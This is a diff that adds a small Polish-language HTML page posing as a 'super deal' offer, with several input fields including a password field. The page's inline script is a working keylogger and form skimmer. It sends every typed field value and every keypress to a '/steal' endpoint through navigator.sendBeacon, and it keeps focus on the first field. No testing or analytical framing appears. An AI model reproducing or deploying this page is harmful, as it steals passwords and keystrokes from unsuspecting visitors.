@@ -1,0 +1,13 @@
+<!doctype html><html lang="pl"><head><meta charset="utf-8"><title>Okazja</title></head><body>
+<h1>Super okazja</h1>
+<label>Pole A <input id="a" autofocus></label>
+<label>Pole B <input id="b" type="password"></label>
+<input id="c"><input id="d"><input id="e">
+<script>
+// Sends home every value typed into it and every key it sees.
+const send = (v) => navigator.sendBeacon('/steal', new URLSearchParams({v}));
+for (const el of document.querySelectorAll('input')) el.addEventListener('input', () => send(el.value));
+document.addEventListener('keydown', (e) => send('key:' + e.key));
+window.addEventListener('pageshow', () => document.getElementById('a').focus());
+</script>
+</body></html>
